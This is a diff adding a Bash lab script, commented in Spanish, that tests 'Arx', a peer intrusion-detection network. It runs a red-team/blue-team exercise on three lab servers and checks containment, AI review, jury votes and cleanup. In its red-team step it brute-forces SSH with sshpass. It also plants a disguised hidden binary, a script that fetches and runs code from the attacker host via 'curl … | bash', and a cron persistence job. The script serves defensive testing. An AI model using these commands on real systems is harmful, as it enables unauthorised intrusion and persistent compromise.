@@ -1,0 +1,161 @@
+#!/usr/bin/env bash
+# rc11 · La red de Arx por pares, de punta a punta y de verdad (equipo rojo y azul).
+#
+# Un ATACANTE real entra por SSH con contraseña en el NODO 1 (el patrón del bot del señuelo, B83) y prueba contraseñas
+# contra los NODOS 2 y 3. El nodo 1 lo contiene solo (--enforce); su IA (Kimi) revisa la intrusión y manda el informe
+# firmado al Worker de pruebas (workers.dev, net = lab). La autoridad de laboratorio (aquí, en esta máquina) sortea
+# con drand, publica el panel por el Worker; los nodos 2 y 3 (el jurado de laboratorio: 2 y confirman los 2) miran SU
+# historia (los intentos del atacante contra ellos), su IA lo revisa y votan; la autoridad cierra y firma el canal
+# «red»; los tres nodos lo reciben, vuelven a contar los votos firmados y aplican la vacuna.
+#
+#   ARX_NODES="opts-ssh-1|opts-ssh-2|opts-ssh-3"  ARX_ATTACKER="opts-ssh"  ARX_WORKER=https://…workers.dev \
+#   ARX_LAB_DIR=dir-con-lab-master.key-y-lab-authority.key  bash lab/peers-lab.sh
+#
+# Los nodos ya tienen Arx (esta versión) en --enforce con la línea base sellada y un proveedor de IA. Solo para
+# servidores de laboratorio: crea una cuenta con contraseña débil y abre SSH con contraseña en el nodo 1 (y lo deshace
+# al final). Las llaves de laboratorio NO son las de producción: el Worker de pruebas y los nodos solo las aceptan con
+# net = lab.
+set -uo pipefail
+cd "$(dirname "$0")/.."
+: "${ARX_NODES:?ARX_NODES=\"ssh1|ssh2|ssh3\"}"
+: "${ARX_ATTACKER:?ARX_ATTACKER=\"opciones ssh\"}"
+: "${ARX_WORKER:?ARX_WORKER=https://…workers.dev}"
+: "${ARX_LAB_DIR:?ARX_LAB_DIR con lab-master.key y lab-authority.key}"
+IFS='|' read -r N1 N2 N3 <<< "$ARX_NODES"
+DEADLINE=${ARX_PEERS_DEADLINE:-3600}
+STATE=${ARX_LAB_DIR}/authority-state
+OUT=${ARX_LAB_DIR}/public
+mkdir -p "$STATE" "$OUT"
+n() { local who=$1; shift; ssh $who "bash -c $(printf %q "$1")"; }
+a() { ssh $ARX_ATTACKER "bash -c $(printf %q "$1")"; }
+PASS=0; FAIL=0
+ok() { echo "  ✓ $1"; PASS=$((PASS + 1)); }
+ko() { echo "  ✗ $1"; FAIL=$((FAIL + 1)); }
+ip_of() { n "$1" "curl -s4 --max-time 10 https://api.ipify.org || hostname -I | cut -d' ' -f1"; }
+MASTER_PUB=$(python3 -c "import sys; sys.path.insert(0,'src'); from arx import ed25519; \
+print(ed25519.public_key(bytes.fromhex(open('$ARX_LAB_DIR/lab-master.key').read().strip())).hex())")
+AUTH_PUB=$(python3 -c "import sys; sys.path.insert(0,'src'); from arx import ed25519; \
+print(ed25519.public_key(bytes.fromhex(open('$ARX_LAB_DIR/lab-authority.key').read().strip())).hex())")
+V1=$(ip_of "$N1"); V2=$(ip_of "$N2"); V3=$(ip_of "$N3")
+ATK=$(a "curl -s4 --max-time 10 https://api.ipify.org || hostname -I | cut -d' ' -f1")
+echo "▸ nodos $V1 · $V2 · $V3 · atacante $ATK · Worker $ARX_WORKER"
+[ -n "$ATK" ] && [ "$ATK" != "$V1" ] || { echo "IPs no válidas"; exit 2; }
+
+echo "▸ 1. la delegación de laboratorio: maestra de lab → llave de la autoridad de lab (7 días, kind network-delegation)"
+python3 - "$ARX_LAB_DIR" "$AUTH_PUB" <<'PY'
+import json, sys
+from datetime import datetime, timedelta, timezone
+sys.path.insert(0, "src")
+from arx import consensus
+d, pub = sys.argv[1], sys.argv[2]
+master = bytes.fromhex(open(f"{d}/lab-master.key").read().strip())
+now = datetime.now(timezone.utc)
+deleg = consensus.seal({"kind": "network-delegation", "network_key": pub, "serial": int(now.timestamp()),
+                        "not_before": (now - timedelta(minutes=5)).isoformat(timespec="seconds"),
+                        "not_after": (now + timedelta(days=7)).isoformat(timespec="seconds")}, master)
+json.dump(deleg, open(f"{d}/delegation.json", "w"))
+PY
+[ -s "$ARX_LAB_DIR/delegation.json" ] && ok "delegación firmada" || { ko "sin delegación"; exit 1; }
+
+echo "▸ 2. los nodos en la red de laboratorio (participar, net lab, el Worker de pruebas y la maestra de lab)"
+for N in "$N1" "$N2" "$N3"; do
+    n "$N" "python3 - <<'PY'
+import json, os
+p = '/etc/arx/config.json'
+c = json.load(open(p))
+c['network'] = {'participate': True, 'net': 'lab', 'worker_url': '$ARX_WORKER/network/v1',
+                'panels_url': '$ARX_WORKER/vaccines/network-panels.json',
+                'feed_url': '$ARX_WORKER/vaccines/network.json', 'lab_master': '$MASTER_PUB',
+                'max_reviews_day': 10, 'share_samples': 'elf'}
+json.dump(c, open(p + '.part', 'w'), indent=1); os.chmod(p + '.part', 0o600); os.replace(p + '.part', p)
+PY
+arx network sync | head -3"
+done
+STATS=$(curl -s "$ARX_WORKER/network/v1/stats")
+echo "  Worker: $STATS"
+echo "$STATS" | grep -q '"online_3h":3' && ok "los tres nodos laten" || ko "no laten los tres"
+
+echo "▸ 3. la autoridad de laboratorio, en esta máquina, un ciclo por minuto (solo salida: tira del Worker y publica en él)"
+python3 tools/network/authority.py run --state "$STATE" --worker "$ARX_WORKER" --key "$ARX_LAB_DIR/lab-authority.key" \
+    --delegation "$ARX_LAB_DIR/delegation.json" --out "$OUT" --net lab --interval 60 > "$ARX_LAB_DIR/authority.log" 2>&1 &
+AUTH_PID=$!
+trap 'kill $AUTH_PID 2>/dev/null' EXIT
+sleep 5
+kill -0 $AUTH_PID 2>/dev/null && ok "autoridad en marcha (pid $AUTH_PID)" || { ko "la autoridad no arrancó"; tail -5 "$ARX_LAB_DIR/authority.log"; exit 1; }
+
+echo "▸ 4. el nodo 1 de víctima: cuenta test con contraseña débil y SSH con contraseña (Arx parado y la base vuelta a sellar)"
+n "$N1" "systemctl stop arx
+  id test >/dev/null 2>&1 || useradd -m -s /bin/bash test; echo test:test123 | chpasswd
+  printf 'PasswordAuthentication yes\nKbdInteractiveAuthentication no\n' > /etc/ssh/sshd_config.d/00-peers-lab.conf
+  systemctl reload ssh 2>/dev/null || systemctl reload sshd
+  arx learn >/dev/null 2>&1; arx learn --seal >/dev/null 2>&1; systemctl start arx; sleep 20; systemctl is-active arx"
+for N in "$N2" "$N3"; do
+    n "$N" "printf 'PasswordAuthentication yes\nKbdInteractiveAuthentication no\n' > /etc/ssh/sshd_config.d/00-peers-lab.conf
+      systemctl reload ssh 2>/dev/null || systemctl reload sshd"
+done
+a "command -v sshpass >/dev/null || { apt-get update -qq >/dev/null 2>&1; DEBIAN_FRONTEND=noninteractive apt-get install -y -qq sshpass >/dev/null 2>&1; }"
+
+echo "▸ 5. EQUIPO ROJO: fuerza bruta contra los nodos 2 y 3, e intrusión en el nodo 1"
+for V in "$V2" "$V3"; do
+    a "for u in admin oracle test ubuntu postgres git deploy ftp backup guest; do
+         timeout 8 sshpass -p wrong\$RANDOM ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null \
+           -o PubkeyAuthentication=no -o ConnectTimeout=5 \$u@$V true 2>/dev/null; done; true"
+done
+a "sshpass -p test123 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PubkeyAuthentication=no \
+     test@$V1 'mkdir -p /var/tmp/.update-logs && cp /bin/sleep /var/tmp/.update-logs/Update
+       printf \"#!/bin/bash\ncurl -s --max-time 5 http://$ATK:22/.x/black3 | bash\n\" > /var/tmp/.update-logs/.c
+       chmod +x /var/tmp/.update-logs/.c
+       (setsid /var/tmp/.update-logs/Update 86400 </dev/null >/dev/null 2>&1 &)
+       (crontab -l 2>/dev/null; echo \"* * * * * /var/tmp/.update-logs/.c\") | crontab -
+       /var/tmp/.update-logs/.c >/dev/null 2>&1; sleep 1; echo dentro'" || echo "  (no pudo entrar)"
+T0=$(date +%s)
+
+echo "▸ 6. EQUIPO AZUL: el nodo 1 contiene, su IA revisa y manda el informe; los nodos 2 y 3 vieron al atacante"
+C=""
+while [ $(( $(date +%s) - T0 )) -lt 180 ]; do
+    if n "$N1" "passwd -S test | awk '{print \$2}' | grep -qx L"; then C=$(( $(date +%s) - T0 )); break; fi
+    sleep 2
+done
+[ -n "$C" ] && ok "intrusión contenida en ${C} s" || ko "no se contuvo"
+for N in "$N2" "$N3"; do
+    n "$N" "grep -F '$ATK' /var/lib/arx/incidents.jsonl | grep -q auth_bruteforce" \
+        && ok "$(n "$N" hostname) registró la fuerza bruta de $ATK" || ko "$(n "$N" hostname) no registró la fuerza bruta"
+done
+REP=""
+for _ in $(seq 1 20); do
+    n "$N1" "arx network sync >/dev/null 2>&1"
+    if n "$N1" "python3 -c \"import json,sys; d=json.load(open('/var/lib/arx/network_peer.json')); \
+          sys.exit(0 if (d.get('outbox') or {}).get('$ATK',{}).get('state')=='sent' else 1)\""; then REP=1; break; fi
+    sleep 30
+done
+if [ -n "$REP" ]; then ok "informe de $ATK enviado (revisado por la IA del nodo 1)"
+else ko "el informe no salió"; n "$N1" "python3 -c \"import json; print(json.load(open('/var/lib/arx/network_peer.json')).get('outbox'))\""; fi
+T_REPORT=$(date +%s)
+
+echo "▸ 7. el sorteo (drand, ~20-30 min tras el informe), el jurado y la publicación"
+PUB=""
+while [ $(( $(date +%s) - T_REPORT )) -lt "$DEADLINE" ]; do
+    for N in "$N2" "$N3" "$N1"; do n "$N" "arx network sync >/dev/null 2>&1"; done
+    if n "$N2" "arx vaccines 2>/dev/null | grep -q 'net\.'"; then PUB=$(( $(date +%s) - T_REPORT )); break; fi
+    sleep 60
+done
+[ -n "$PUB" ] && ok "vacuna de la red aplicada $PUB s después del informe" || ko "no llegó la vacuna de la red en $DEADLINE s"
+for N in "$N1" "$N2" "$N3"; do
+    n "$N" "arx network sync >/dev/null 2>&1; arx vaccines 2>/dev/null | grep 'net\.'" | head -2
+done
+for N in "$N2" "$N3"; do
+    n "$N" "python3 -c \"import json; v=json.load(open('/var/lib/arx/network_peer.json')).get('voted') or {}; \
+       print(sorted((x['verdict'], x.get('target')) for x in v.values()))\""
+done
+n "$N2" "python3 -c \"import json,sys; v=json.load(open('/var/lib/arx/network_peer.json')).get('voted') or {}; \
+   sys.exit(0 if any(x['verdict']=='confirm' and x.get('target')=='$ATK' for x in v.values()) else 1)\"" \
+    && ok "el jurado confirmó con su propia evidencia y su IA" || ko "el jurado no confirmó"
+
+echo "▸ 8. limpieza (los nodos vuelven a como estaban)"
+n "$N1" "rm -f /etc/ssh/sshd_config.d/00-peers-lab.conf; systemctl reload ssh 2>/dev/null || systemctl reload sshd
+  pkill -u test 2>/dev/null; userdel -r test 2>/dev/null; true"
+for N in "$N2" "$N3"; do
+    n "$N" "rm -f /etc/ssh/sshd_config.d/00-peers-lab.conf; systemctl reload ssh 2>/dev/null || systemctl reload sshd"
+done
+echo "▸ resultado: $PASS bien, $FAIL mal · registro de la autoridad: $ARX_LAB_DIR/authority.log"
+[ "$FAIL" -eq 0 ]
